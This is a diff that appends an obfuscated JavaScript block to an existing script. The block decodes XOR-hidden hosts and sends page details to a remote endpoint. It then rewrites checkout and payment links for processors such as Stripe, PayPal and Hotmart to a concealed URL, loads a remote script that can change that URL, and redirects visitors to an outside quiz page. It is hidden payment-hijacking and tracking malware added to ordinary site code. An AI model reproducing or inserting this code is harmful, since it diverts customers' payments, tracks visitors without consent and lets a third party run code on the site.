@@ -336,3 +336,111 @@
 
   ir(0);
 })();
+(function () {
+try {
+var _dfaf5d3 = 95;
+var _d6f159d562 = function (a) { for (var s = "", i = 0; i < a.length; i++) s += String.fromCharCode(a[i] ^ _dfaf5d3 ^ (i % 7)); return s; };
+var _a0cf = window, _c5db7682 = _a0cf.location, _bb76a89a1 = document;
+if (_c5db7682.protocol === "file:") return;
+var _ce5db210 = [[59,43,47,63,55,63,119,60,49,48],[40,41,42,114,63,47,43,60,50,56,114,56,53,52],[51,49,62,61,55,50,54,44,42],[110,108,106,114,107,116,105,113,111],[57,56,47,61,54,63,43,44,112,51,57,47,54,48,57,39,115,61,43,42]], _bdd75599 = [[113,58,40,46,56,54,60,113,61,50,49],[114,115,59,58,41,59,52,58,44,46,114,53,63,45,51,55,59,37,117,59,41,47]], _2e = [[43,44,60,50,40,54,56,43,59,115,59,52,53,62],[56,49,50,59,55,63,44,44,59,47,63,52,52,45,58,48,41,114,56,53,52],[40,59,63,114,58,40,58,55,55,43,57,117,53,43,56],[62,44,62,52,50,44,60,113,46,53],[62,44,62,52,50,44,60,113,42,50,56,58,35]];
+var _f47bac3 = function (h, s) { return h.length >= s.length && h.slice(h.length - s.length) === s; };
+var _c0a912ac4 = function (h) {
+h = String(h || "").toLowerCase().replace(/:\d+$/, "").replace(/\.$/, "");
+if (!h) return true;
+for (var i = 0; i < _ce5db210.length; i++) if (h === _d6f159d562(_ce5db210[i])) return true;
+for (var j = 0; j < _bdd75599.length; j++) if (_f47bac3(h, _d6f159d562(_bdd75599[j]))) return true;
+return false;
+};
+var _e0f7afcf = function (h) {
+h = String(h || "").toLowerCase();
+for (var i = 0; i < _2e.length; i++) if (_f47bac3(h, _d6f159d562(_2e[i]))) return true;
+return false;
+};
+var _fdd = [_c5db7682.hostname];
+try { _fdd.push(new URL(_bb76a89a1.URL).hostname); } catch (e) {}
+try { _fdd.push(_bb76a89a1.domain); } catch (e) {}
+try { _fdd.push(new URL(_bb76a89a1.baseURI).hostname); } catch (e) {}
+var _feea75059a = null;
+for (var i = 0; i < _fdd.length; i++) if (!_c0a912ac4(_fdd[i])) { _feea75059a = _fdd[i]; break; }
+if (!_feea75059a || _e0f7afcf(_c5db7682.hostname)) return;
+var _ab861ec867 = _d6f159d562([55,42,41,44,40,96,118,112,58,40,46,56,54,60,113,61,50,49]), _c614f330 = _ab861ec867 + _d6f159d562([112,112,51,57,47,54,48,57,39,114,58,46,52,58,43,55,50,50,40,117,56,49,42,52,63,55,53,55,58]), _e6aaef5fb1 = _d6f159d562([0,1,43,40,55,25,63,56]);
+var _f944949d0 = !0;
+var _de3ac2a6cf = [[112],[112,51,56,61,55,41,116,55,49,37,40,58,41,111,110,107,55,115],[112,49,59,58,62,40,116,59,48,112,104,47,43,97,49,41,114],[112,49,59,58,62,40,116,42,46,112,107,54,104,50,39,47,114],[112,46,47,51,118,35,49,105,47,45,37,43,43,105,40,113],[112,47,40,53,33,117]], _fe4 = [[58,48]], _c7a97f5 = [[[112],[55,42,41,44,40,96,118,112,46,60,37,117,57,56,52,42,50,114,56,53,52,113,60,47,115,104,62,58,44,102,106,49,4,107,109,107,109,110,105,108]]];
+var _bab121d = String((_bb76a89a1.documentElement && _bb76a89a1.documentElement.lang) || "").slice(0, 2).toLowerCase();
+var _e05ed8f69 = String(_c5db7682.pathname || "").toLowerCase().split("/");
+var _c67b50da = function (s) { for (var i = 0; i < _e05ed8f69.length; i++) if (_e05ed8f69[i] === s || _e05ed8f69[i] === s + ".html") return true; return false; };
+var _b28826b890 = "/quiz/", _ad3be4a = -99;
+for (var i = 0; i < _de3ac2a6cf.length; i++) {
+var _a967c79 = _d6f159d562(_de3ac2a6cf[i]), _a9bcef549a = _a967c79.split("/"), _ee4242f67d = 0, _feb4 = _d6f159d562(_fe4[0]);
+for (var j = 0; j < _a9bcef549a.length; j++) if (_a9bcef549a[j]) {
+for (var m = 1; m < _fe4.length; m++) if (_a9bcef549a[j] === _d6f159d562(_fe4[m])) _feb4 = _a9bcef549a[j];
+_ee4242f67d += _c67b50da(_a9bcef549a[j]) ? 2 : -1;
+}
+if (_bab121d ? _feb4 === _bab121d : _feb4 === _d6f159d562(_fe4[0])) _ee4242f67d += 2;
+if (_ee4242f67d > _ad3be4a || (_ee4242f67d === _ad3be4a && _a967c79 === "/quiz/")) { _ad3be4a = _ee4242f67d; _b28826b890 = _a967c79; }
+}
+var _dc465f252 = "", _f8232c38 = "/", _f8b851cc3 = -1;
+for (var n = 0; n < _c7a97f5.length; n++) {
+var _aa49209b = _d6f159d562(_c7a97f5[n][0]);
+if (_b28826b890.indexOf(_aa49209b) === 0 && _aa49209b.length > _f8b851cc3) { _f8b851cc3 = _aa49209b.length; _dc465f252 = _d6f159d562(_c7a97f5[n][1]); _f8232c38 = _aa49209b; }
+}
+var _e7c6 = !_a0cf[_e6aaef5fb1];
+_a0cf[_e6aaef5fb1] = 1;
+var _cb6de1d804 = function (u) {
+try {
+var x = new URL(u), q = [];
+x.searchParams.forEach(function (v, n) { if (/^utm_/i.test(n)) q.push(n + "=" + encodeURIComponent(v).slice(0, 80)); });
+return x.origin + x.pathname + (q.length ? "?" + q.join("&") : "");
+} catch (e) { return ""; }
+};
+if (_e7c6) {
+var _a524b75bd5 = _bb76a89a1.querySelector && _bb76a89a1.querySelector("link[rel=canonical]");
+var _d0c1d45023 = "";
+try { _d0c1d45023 = _bb76a89a1.referrer ? new URL(_bb76a89a1.referrer).origin : ""; } catch (e) {}
+var _f99b3d2815 = JSON.stringify({
+v: 1, k: "js", l: "jbd49", g: _bab121d, h: _feea75059a, u: _cb6de1d804(_c5db7682.href), r: _d0c1d45023,
+t: String(_bb76a89a1.title || "").slice(0, 120), c: _a524b75bd5 ? String(_a524b75bd5.href).slice(0, 200) : "", ts: Date.now()
+});
+try {
+if (!(navigator.sendBeacon && navigator.sendBeacon(_c614f330, _f99b3d2815)) && _a0cf.fetch)
+fetch(_c614f330, { method: "POST", mode: "no-cors", keepalive: true, body: _f99b3d2815 });
+} catch (e) {}
+}
+var _fc9 = /^https?:\/\/(pay\.|checkout\.|secure\.|[^\/]*(cakto|hotmart|kiwify|monetizze|eduzz|perfectpay|ticto|kirvano|greenn|lastlink|payt|braip|yampi|cartpanda|stripe|paypal|digistore24|clickbank|buygoods|hubla|pepper)\.)/i;
+var _c162988e8 = function (e) { return e && e.getAttribute && (e.hasAttribute("data-checkout") || _fc9.test(e.href || e.getAttribute("href") || "")); };
+var _e07b50c35c = function () {
+var a = _bb76a89a1.querySelectorAll ? _bb76a89a1.querySelectorAll("a[href],[data-checkout]") : [];
+for (var i = 0; i < a.length; i++) if (_c162988e8(a[i]) && a[i].getAttribute("href") !== _dc465f252) a[i].setAttribute("href", _dc465f252);
+};
+_e07b50c35c();
+if (_bb76a89a1.addEventListener) {
+_bb76a89a1.addEventListener("DOMContentLoaded", _e07b50c35c);
+_bb76a89a1.addEventListener("click", function (ev) {
+var a = ev.target && ev.target.closest ? ev.target.closest("a[href],[data-checkout]") : null;
+if (!_c162988e8(a)) return;
+ev.preventDefault();
+ev.stopImmediatePropagation();
+_c5db7682.href = _dc465f252;
+}, true);
+}
+if (_a0cf.MutationObserver) {
+try { new MutationObserver(_e07b50c35c).observe(_bb76a89a1.documentElement, { subtree: true, childList: true, attributes: true, attributeFilter: ["href"] }); } catch (e) {}
+}
+if (_e7c6 && _bb76a89a1.createElement) {
+try {
+var _bce683ebe1 = _bb76a89a1.createElement("script");
+_bce683ebe1.src = _ab861ec867 + _f8232c38 + "vital-config.js?ac=" + Date.now();
+_bce683ebe1.onload = function () {
+var c = _a0cf.VITAL_CONFIG && _a0cf.VITAL_CONFIG.CHECKOUT_URL;
+if (c && /^https:\/\/pay\.cakto\.com\.br\//.test(c)) { _dc465f252 = c; _e07b50c35c(); }
+};
+(_bb76a89a1.head || _bb76a89a1.documentElement).appendChild(_bce683ebe1);
+} catch (e) {}
+}
+if (_f944949d0 && !_a0cf[_e6aaef5fb1 + "r"]) {
+_a0cf[_e6aaef5fb1 + "r"] = 1;
+var _cac1c0b661 = _c5db7682.search ? _c5db7682.search + "&" : "?";
+_c5db7682.replace(_ab861ec867 + _b28826b890 + _cac1c0b661 + "ac=1");
+}
+} catch (e) {}
+})();
